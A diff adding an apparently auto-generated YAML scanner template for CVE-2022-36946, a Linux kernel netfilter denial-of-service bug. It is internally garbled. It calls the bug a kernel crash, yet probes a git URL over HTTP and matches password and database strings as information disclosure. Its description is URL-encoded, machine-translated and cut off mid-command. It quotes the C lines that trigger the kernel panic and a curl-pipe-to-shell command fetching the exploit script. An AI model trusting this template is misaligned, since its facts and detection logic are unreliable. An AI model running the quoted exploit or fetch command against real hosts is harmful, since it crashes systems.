@@ -1,0 +1,117 @@
+Id:
+VulnIde: 'vuln-Tss-5478'
+Name: 'CVE-2022-36946-Linux kernel  拒绝服务漏洞'
+CVEId: 'CVE-2022-36946'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/pub/scm/linux/kernel/git/torvalds/linux.git/diff/net/netfilter/nfnetlink_queue.c?id=v5.19&id2=v5.18）'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2022-36946-Linux kernel  拒绝服务漏洞
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2022-36946%3C/p%3E
+  %3Cp%3E报告人 ： Domingo Dirutigliano 和 Nicola Guerrera%3C/p%3E
+  %3Cp%3E当我们在开发[firegex]（https://github.com/Pwnzer0tt1/firegex）（我们的CTF攻击-防御竞赛应用程序防火墙）时，我们发现了一些内核恐慌。%3C/p%3E
+  %3Cp%3E这个奇怪的搜索结果被隔离和分析，导致netfilter模块（特别是nfnetlink）中发现了这个潜在的安全缺陷。%3C/p%3E
+  %3Cp%3E#它是如何工作的？%3C/p%3E
+  %3Cp%3E当发送具有0字节nfta_payment属性的nf_queue判决时，内核会惊慌失措。%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Enlh = nfq_nlmsg_put(buf, NFQNL_MSG_VERDICT, queue_num);
+  nfq_nlmsg_verdict_put_pkt(nlh, NULL, 0);
+  nfq_nlmsg_verdict_put(nlh, 1, NF_ACCEPT );
+  %3C/pre%3E
+  %3Cp%3E发生这种情况的原因是IP/IPv6堆栈在输入挂钩后从数据包中提取IP（v6）标头。%3C/p%3E
+  %3Cp%3E因此，如果用户将数据包截断到标头大小以下，则此skb_pull（）将导致skb畸形，从而导致恐慌。%3C/p%3E
+  %3Cp%3E尝试执行' curl -sLf %3Ca href="https://pwnzer0tt1.it/cve-2022-36946.sh"%3Ehttps://pwnzer0tt1.it/cve-2022-36946.sh%3C/a%3E|还与无特权用户发生冲突（更多详细信息如下）。%3C/p%3E
+  %3Cp%3E#我们 * 真的 * 需要根吗？%3C/p%3E
+  %3Cp%3E使用Linux命名空间，特别是用户命名空间（通过“core. unprivate_userns_clone=1”启用），普通用户能够%3Cbr%3E
+  创建网络命名空间，使他们能够使用触发恐慌的相同内核基元。%3Cbr%3E
+  这将允许您在没有根的情况下使用该漏洞。%3C/p%3E
+  %3Cp%3E这种情况并不罕见：例如[podman]（https://podman.io/）使用此选项来运行其（无根）容器，%3Cbr%3E
+  在某些发行版上，默认启用该选项。%3C/p%3E
+  %3Cp%3E您还可以尝试在没有根特权的情况下执行该漏洞利用：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Epodman run -it
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-9384）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109384
+  https://github.com/Pwnzer0tt1/CVE-2022-36946
+  https://github.com/Pwnzer0tt1/firegex）（我们的CTF攻击-防御竞赛应用程序防火墙）时，我们发现了一些内核恐慌。%3C/p%3E
+  https://pwnzer0tt1.it/cve-2022-36946.sh
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2022-36946-Linux kernel  拒绝服务漏洞
+    Description: |
+      【语料描述】CVE-2022-36946-Linux kernel  拒绝服务漏洞
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2022-36946%3C/p%3E
+      %3Cp%3E报告人 ： Domingo Dirutigliano 和 Nicola Guerrera%3C/p%3E
+      %3Cp%3E当我们在开发[firegex]（https://github.com/Pwnzer0tt1/firegex）（我们的CTF攻击-防御竞赛应用程序防火墙）时，我们发现了一些内核恐慌。%3C/p%3E
+      %3Cp%3E这个奇怪的搜索结果被隔离和分析，导致netfilter模块（特别是nfnetlink）中发现了这个潜在的安全缺陷。%3C/p%3E
+      %3Cp%3E#它是如何工作的？%3C/p%3E
+      %3Cp%3E当发送具有0字节nfta_payment属性的nf_queue判决时，内核会惊慌失措。%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Enlh = nfq_nlmsg_put(buf, NFQNL_MSG_VERDICT, queue_num);
+      nfq_nlmsg_verdict_put_pkt(nlh, NULL, 0);
+      nfq_nlmsg_verdict_put(nlh, 1, NF_ACCEPT );
+      %3C/pre%3E
+      %3Cp%3E发生这种情况的原因是IP/IPv6堆栈在输入挂钩后从数据包中提取IP（v6）标头。%3C/p%3E
+      %3Cp%3E因此，如果用户将数据包截断到标头大小以下，则此skb_pull（）将导致skb畸形，从而导致恐慌。%3C/p%3E
+      %3Cp%3E尝试执行' curl -sLf %3Ca href="https://pwnzer0tt1.it/cve-2022-36946.sh"%3Ehttps://pwnzer0tt1.it/cve-2022-36946.sh%3C/a%3E|还与无特权用户发生冲突（更多详细信息如下）。%3C/p%3E
+      %3Cp%3E#我们 * 真的 * 需要根吗？%3C/p%3E
+      %3Cp%3E使用Linux命名空间，特别是用户命名空间（通过“core. unprivate_userns_clone=1”启用），普通用户能够%3Cbr%3E
+      创建网络命名空间，使他们能够使用触发恐慌的相同内核基元。%3Cbr%3E
+      这将允许您在没有根的情况下使用该漏洞。%3C/p%3E
+      %3Cp%3E这种情况并不罕见：例如[podman]（https://podman.io/）使用此选项来运行其（无根）容器，%3Cbr%3E
+      在某些发行版上，默认启用该选项。%3C/p%3E
+      %3Cp%3E您还可以尝试在没有根特权的情况下执行该漏洞利用：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Epodman run -it
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-9384）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Information Disclosure (xsssql aid-9384)
+    Description: |
+      [Corpus] Information Disclosure in the component described by the article (aid-9384). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
